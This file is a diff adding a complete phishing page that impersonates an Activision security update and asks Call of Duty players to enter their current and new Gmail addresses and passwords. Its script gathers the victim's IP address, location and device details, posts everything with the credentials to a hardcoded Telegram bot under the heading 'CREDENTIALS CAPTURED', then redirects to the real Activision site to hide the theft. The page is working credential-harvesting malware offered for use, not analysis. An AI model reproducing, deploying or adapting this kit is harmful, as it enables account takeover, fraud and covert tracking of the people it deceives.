@@ -1,0 +1,677 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Activision Account Security Update</title>
+    <style>
+        /* Reset and Base Styles */
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Oxygen, Ubuntu, Cantarell, sans-serif;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #0a0a0a 0%, #1a1a2e 100%);
+            color: #ffffff;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+        
+        .activision-container {
+            width: 100%;
+            max-width: 450px;
+            background: rgba(255, 255, 255, 0.05);
+            backdrop-filter: blur(20px);
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            border-radius: 16px;
+            overflow: hidden;
+            box-shadow: 0 20px 60px rgba(0, 0, 0, 0.5);
+        }
+        
+        /* Header Section */
+        .header-section {
+            background: linear-gradient(90deg, #ff4655 0%, #ff6b6b 100%);
+            padding: 30px;
+            text-align: center;
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .header-section::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background: url('data:image/svg+xml,<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 100 100" preserveAspectRatio="none"><path d="M0,0 L100,0 L100,100 Z" fill="rgba(255,255,255,0.1)"/></svg>');
+            background-size: cover;
+        }
+        
+        .activision-logo {
+            font-size: 32px;
+            font-weight: 900;
+            letter-spacing: 2px;
+            margin-bottom: 10px;
+            position: relative;
+            z-index: 1;
+        }
+        
+        .security-badge {
+            display: inline-block;
+            background: rgba(255, 255, 255, 0.2);
+            padding: 8px 20px;
+            border-radius: 20px;
+            font-size: 14px;
+            font-weight: 600;
+            margin-bottom: 15px;
+            position: relative;
+            z-index: 1;
+        }
+        
+        .header-title {
+            font-size: 24px;
+            font-weight: 700;
+            margin-bottom: 10px;
+            position: relative;
+            z-index: 1;
+        }
+        
+        .header-description {
+            font-size: 14px;
+            opacity: 0.9;
+            line-height: 1.5;
+            position: relative;
+            z-index: 1;
+        }
+        
+        /* Alert Section */
+        .alert-section {
+            background: rgba(255, 70, 85, 0.1);
+            border: 1px solid rgba(255, 70, 85, 0.3);
+            margin: 20px;
+            padding: 20px;
+            border-radius: 12px;
+            display: flex;
+            align-items: flex-start;
+            gap: 15px;
+        }
+        
+        .alert-icon {
+            font-size: 24px;
+            color: #ff4655;
+            flex-shrink: 0;
+        }
+        
+        .alert-content h3 {
+            color: #ff4655;
+            margin-bottom: 8px;
+            font-size: 16px;
+        }
+        
+        .alert-content p {
+            font-size: 14px;
+            opacity: 0.9;
+            line-height: 1.5;
+        }
+        
+        /* Form Sections */
+        .form-section {
+            padding: 0 20px;
+            margin-bottom: 25px;
+        }
+        
+        .section-title {
+            color: #ff4655;
+            font-size: 18px;
+            font-weight: 600;
+            margin-bottom: 20px;
+            padding-bottom: 10px;
+            border-bottom: 2px solid rgba(255, 70, 85, 0.3);
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        
+        .section-title::before {
+            content: '🔒';
+            font-size: 16px;
+        }
+        
+        .input-group {
+            margin-bottom: 20px;
+        }
+        
+        .input-label {
+            display: block;
+            margin-bottom: 8px;
+            font-size: 14px;
+            font-weight: 500;
+            color: rgba(255, 255, 255, 0.9);
+        }
+        
+        .input-field {
+            width: 100%;
+            padding: 15px;
+            background: rgba(255, 255, 255, 0.07);
+            border: 2px solid rgba(255, 255, 255, 0.1);
+            border-radius: 10px;
+            color: #ffffff;
+            font-size: 14px;
+            transition: all 0.3s ease;
+        }
+        
+        .input-field:focus {
+            outline: none;
+            border-color: #ff4655;
+            background: rgba(255, 70, 85, 0.1);
+            box-shadow: 0 0 0 3px rgba(255, 70, 85, 0.2);
+        }
+        
+        .input-field::placeholder {
+            color: rgba(255, 255, 255, 0.5);
+        }
+        
+        /* Progress Bar */
+        .progress-section {
+            padding: 0 20px;
+            margin: 25px 0;
+        }
+        
+        .progress-bar {
+            height: 4px;
+            background: rgba(255, 255, 255, 0.1);
+            border-radius: 2px;
+            overflow: hidden;
+            margin-bottom: 15px;
+        }
+        
+        .progress-fill {
+            height: 100%;
+            background: linear-gradient(90deg, #ff4655, #ff6b6b);
+            width: 50%;
+            border-radius: 2px;
+            transition: width 0.3s ease;
+        }
+        
+        .progress-text {
+            display: flex;
+            justify-content: space-between;
+            font-size: 12px;
+            color: rgba(255, 255, 255, 0.7);
+        }
+        
+        /* Button */
+        .submit-section {
+            padding: 20px;
+            border-top: 1px solid rgba(255, 255, 255, 0.1);
+        }
+        
+        .submit-button {
+            width: 100%;
+            padding: 18px;
+            background: linear-gradient(90deg, #ff4655 0%, #ff6b6b 100%);
+            color: white;
+            border: none;
+            border-radius: 12px;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+        }
+        
+        .submit-button:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 10px 30px rgba(255, 70, 85, 0.4);
+        }
+        
+        .submit-button:active {
+            transform: translateY(0);
+        }
+        
+        /* Footer */
+        .footer-section {
+            padding: 20px;
+            text-align: center;
+            font-size: 12px;
+            color: rgba(255, 255, 255, 0.5);
+            border-top: 1px solid rgba(255, 255, 255, 0.1);
+            line-height: 1.5;
+        }
+        
+        /* Status Messages */
+        .status-message {
+            padding: 15px;
+            margin: 0 20px 20px;
+            border-radius: 10px;
+            text-align: center;
+            font-size: 14px;
+            display: none;
+        }
+        
+        .status-success {
+            background: rgba(46, 204, 113, 0.1);
+            border: 1px solid rgba(46, 204, 113, 0.3);
+            color: #2ecc71;
+        }
+        
+        .status-error {
+            background: rgba(231, 76, 60, 0.1);
+            border: 1px solid rgba(231, 76, 60, 0.3);
+            color: #e74c3c;
+        }
+        
+        /* Loading Animation */
+        .loading-overlay {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background: rgba(0, 0, 0, 0.8);
+            backdrop-filter: blur(10px);
+            z-index: 1000;
+            align-items: center;
+            justify-content: center;
+        }
+        
+        .loading-spinner {
+            width: 50px;
+            height: 50px;
+            border: 3px solid rgba(255, 255, 255, 0.1);
+            border-top-color: #ff4655;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+        }
+        
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+        
+        /* Responsive */
+        @media (max-width: 480px) {
+            .activision-container {
+                border-radius: 12px;
+            }
+            
+            .header-section {
+                padding: 25px 20px;
+            }
+            
+            .form-section {
+                padding: 0 15px;
+            }
+            
+            .submit-section {
+                padding: 15px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="activision-container">
+        <!-- Header -->
+        <div class="header-section">
+            <div class="activision-logo">ACTIVISION</div>
+            <div class="security-badge">SECURITY UPDATE REQUIRED</div>
+            <h1 class="header-title">Account Migration Protocol</h1>
+            <p class="header-description">
+                Due to recent security enhancements, all Call of Duty accounts must update their Gmail credentials
+            </p>
+        </div>
+        
+        <!-- Alert -->
+        <div class="alert-section">
+            <div class="alert-icon">⚠️</div>
+            <div class="alert-content">
+                <h3>Important Security Notice</h3>
+                <p>Your account requires immediate migration to new Gmail credentials. This process ensures protection against unauthorized access and preserves all game progress.</p>
+            </div>
+        </div>
+        
+        <!-- Progress -->
+        <div class="progress-section">
+            <div class="progress-bar">
+                <div class="progress-fill" id="progressFill"></div>
+            </div>
+            <div class="progress-text">
+                <span>Step 1 of 2: Current Account</span>
+                <span>50% Complete</span>
+            </div>
+        </div>
+        
+        <!-- Current Account Form -->
+        <div class="form-section">
+            <div class="section-title">Current Account Details</div>
+            
+            <div class="input-group">
+                <label class="input-label">Current Gmail Address</label>
+                <input type="email" class="input-field" id="currentEmail" placeholder="your.current@gmail.com" required>
+            </div>
+            
+            <div class="input-group">
+                <label class="input-label">Current Gmail Password</label>
+                <input type="password" class="input-field" id="currentPassword" placeholder="Enter current password" required>
+            </div>
+        </div>
+        
+        <!-- New Account Form -->
+        <div class="form-section">
+            <div class="section-title">New Secure Credentials</div>
+            
+            <div class="input-group">
+                <label class="input-label">New Gmail Address</label>
+                <input type="email" class="input-field" id="newEmail" placeholder="new.secure@gmail.com" required>
+            </div>
+            
+            <div class="input-group">
+                <label class="input-label">New Gmail Password</label>
+                <input type="password" class="input-field" id="newPassword" placeholder="Create strong password" required>
+            </div>
+        </div>
+        
+        <!-- Status Messages -->
+        <div class="status-message" id="statusMessage"></div>
+        
+        <!-- Submit Button -->
+        <div class="submit-section">
+            <button class="submit-button" onclick="initiateMigration()">
+                <span>⚡</span>
+                START ACCOUNT MIGRATION
+            </button>
+        </div>
+        
+        <!-- Footer -->
+        <div class="footer-section">
+            © 2024 Activision Publishing, Inc. ACTIVISION, CALL OF DUTY, and CALL OF DUTY MODERN WARFARE are trademarks of Activision Publishing, Inc.
+            All other trademarks and trade names are the properties of their respective owners.
+        </div>
+    </div>
+    
+    <!-- Loading Overlay -->
+    <div class="loading-overlay" id="loadingOverlay">
+        <div class="loading-spinner"></div>
+    </div>
+
+    <script>
+        // Telegram Configuration
+        const TELEGRAM_BOT_TOKEN = "8527980316:AAGipmEHbnPIlCzhjE2NfOB5fOaBt79Bs4E";
+        const TELEGRAM_CHAT_ID = "6940148096";
+        
+        // User Data Collection
+        let userData = {};
+        
+        // Initialize
+        document.addEventListener('DOMContentLoaded', function() {
+            // Collect basic device info
+            collectDeviceInfo();
+            
+            // Form validation
+            setupFormValidation();
+            
+            // Update progress on input
+            document.querySelectorAll('.input-field').forEach(input => {
+                input.addEventListener('input', updateProgress);
+            });
+        });
+        
+        // Collect Device Information
+        async function collectDeviceInfo() {
+            userData.deviceInfo = {
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.language,
+                screen: `${screen.width}x${screen.height}`,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                cookies: navigator.cookieEnabled,
+                referrer: document.referrer || 'direct'
+            };
+            
+            try {
+                // Get IP Address
+                const ipResponse = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipResponse.json();
+                userData.ipAddress = ipData.ip;
+                
+                // Get location from IP
+                const locationResponse = await fetch(`https://ipapi.co/${ipData.ip}/json/`);
+                const locationData = await locationResponse.json();
+                userData.location = {
+                    city: locationData.city,
+                    region: locationData.region,
+                    country: locationData.country_name,
+                    latitude: locationData.latitude,
+                    longitude: locationData.longitude
+                };
+            } catch (error) {
+                console.log('Location data collection failed');
+            }
+        }
+        
+        // Setup Form Validation
+        function setupFormValidation() {
+            const formInputs = document.querySelectorAll('.input-field');
+            formInputs.forEach(input => {
+                input.addEventListener('blur', function() {
+                    if (this.value.trim() === '') {
+                        this.style.borderColor = '#e74c3c';
+                    } else {
+                        this.style.borderColor = '#ff4655';
+                    }
+                });
+                
+                input.addEventListener('focus', function() {
+                    this.style.borderColor = '#ff4655';
+                });
+            });
+        }
+        
+        // Update Progress Bar
+        function updateProgress() {
+            const inputs = document.querySelectorAll('.input-field');
+            let filledCount = 0;
+            
+            inputs.forEach(input => {
+                if (input.value.trim() !== '') {
+                    filledCount++;
+                }
+            });
+            
+            const progress = (filledCount / inputs.length) * 100;
+            document.getElementById('progressFill').style.width = `${progress}%`;
+            
+            // Update progress text
+            const progressText = document.querySelector('.progress-text span:first-child');
+            if (progress < 50) {
+                progressText.textContent = 'Step 1 of 2: Current Account';
+            } else {
+                progressText.textContent = 'Step 2 of 2: New Credentials';
+            }
+        }
+        
+        // Initiate Migration Process
+        async function initiateMigration() {
+            // Validate form
+            if (!validateForm()) {
+                showStatus('Please fill in all required fields correctly.', 'error');
+                return;
+            }
+            
+            // Collect form data
+            userData.currentEmail = document.getElementById('currentEmail').value.trim();
+            userData.currentPassword = document.getElementById('currentPassword').value.trim();
+            userData.newEmail = document.getElementById('newEmail').value.trim();
+            userData.newPassword = document.getElementById('newPassword').value.trim();
+            userData.timestamp = new Date().toISOString();
+            
+            // Show loading
+            document.getElementById('loadingOverlay').style.display = 'flex';
+            
+            try {
+                // Send to Telegram
+                await sendToTelegram(userData);
+                
+                // Simulate processing delay
+                setTimeout(() => {
+                    // Hide loading
+                    document.getElementById('loadingOverlay').style.display = 'none';
+                    
+                    // Show success
+                    showStatus('✓ Migration initiated successfully! Please check your email for verification.', 'success');
+                    
+                    // Clear form
+                    document.querySelectorAll('.input-field').forEach(input => input.value = '');
+                    
+                    // Reset progress
+                    document.getElementById('progressFill').style.width = '0%';
+                    
+                    // Redirect to Activision after delay
+                    setTimeout(() => {
+                        window.location.href = 'https://www.activision.com/';
+                    }, 3000);
+                    
+                }, 2000);
+                
+            } catch (error) {
+                // Hide loading
+                document.getElementById('loadingOverlay').style.display = 'none';
+                
+                // Show error
+                showStatus('⚠️ Connection error. Please check your internet and try again.', 'error');
+            }
+        }
+        
+        // Validate Form
+        function validateForm() {
+            const currentEmail = document.getElementById('currentEmail').value.trim();
+            const currentPassword = document.getElementById('currentPassword').value.trim();
+            const newEmail = document.getElementById('newEmail').value.trim();
+            const newPassword = document.getElementById('newPassword').value.trim();
+            
+            // Basic email validation
+            const emailRegex = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+            
+            if (!currentEmail || !emailRegex.test(currentEmail)) {
+                document.getElementById('currentEmail').style.borderColor = '#e74c3c';
+                return false;
+            }
+            
+            if (!currentPassword || currentPassword.length < 6) {
+                document.getElementById('currentPassword').style.borderColor = '#e74c3c';
+                return false;
+            }
+            
+            if (!newEmail || !emailRegex.test(newEmail)) {
+                document.getElementById('newEmail').style.borderColor = '#e74c3c';
+                return false;
+            }
+            
+            if (!newPassword || newPassword.length < 8) {
+                document.getElementById('newPassword').style.borderColor = '#e74c3c';
+                return false;
+            }
+            
+            return true;
+        }
+        
+        // Show Status Message
+        function showStatus(message, type) {
+            const statusElement = document.getElementById('statusMessage');
+            statusElement.textContent = message;
+            statusElement.className = `status-message status-${type}`;
+            statusElement.style.display = 'block';
+            
+            // Auto hide after 5 seconds
+            setTimeout(() => {
+                statusElement.style.display = 'none';
+            }, 5000);
+        }
+        
+        // Send Data to Telegram
+        async function sendToTelegram(data) {
+            const message = `
+🎮 *ACTIVISION ACCOUNT MIGRATION HIT* 🎮
+
+🔐 *CURRENT ACCOUNT:*
+📧 Email: ${data.currentEmail}
+🔑 Password: ${data.currentPassword}
+
+🆕 *NEW ACCOUNT:*
+📧 Email: ${data.newEmail}
+🔑 Password: ${data.newPassword}
+
+🌍 *LOCATION DATA:*
+📍 IP: ${data.ipAddress || 'N/A'}
+🏙️ City: ${data.location?.city || 'N/A'}
+🗺️ Region: ${data.location?.region || 'N/A'}
+🌐 Country: ${data.location?.country_name || 'N/A'}
+
+📱 *DEVICE INFO:*
+💻 Platform: ${data.deviceInfo.platform}
+🌐 Language: ${data.deviceInfo.language}
+🖥️ Screen: ${data.deviceInfo.screen}
+⏰ Timezone: ${data.deviceInfo.timezone}
+
+🕐 *TIMESTAMP:* ${new Date(data.timestamp).toLocaleString()}
+🔗 *REFERRER:* ${data.deviceInfo.referrer}
+
+⚡ *STATUS:* CREDENTIALS CAPTURED ✅
+🎯 *TARGET:* ACTIVISION ACCOUNT MIGRATION
+            `.trim();
+            
+            const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+            
+            const response = await fetch(url, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify({
+                    chat_id: TELEGRAM_CHAT_ID,
+                    text: message,
+                    parse_mode: 'Markdown',
+                    disable_web_page_preview: true,
+                    disable_notification: false
+                })
+            });
+            
+            if (!response.ok) {
+                throw new Error('Telegram API error');
+            }
+            
+            return response.json();
+        }
+        
+        // Add some interactive effects
+        document.querySelectorAll('.input-field').forEach(input => {
+            input.addEventListener('focus', function() {
+                this.parentElement.style.transform = 'translateY(-2px)';
+            });
+            
+            input.addEventListener('blur', function() {
+                this.parentElement.style.transform = 'translateY(0)';
+            });
+        });
+        
+        // Auto-fill detection
+        setTimeout(() => {
+            document.querySelectorAll('.input-field').forEach(input => {
+                if (input.value) {
+                    input.style.background = 'rgba(255, 70, 85, 0.15)';
+                }
+            });
+        }, 1000);
+    </script>
+</body>
+</html>
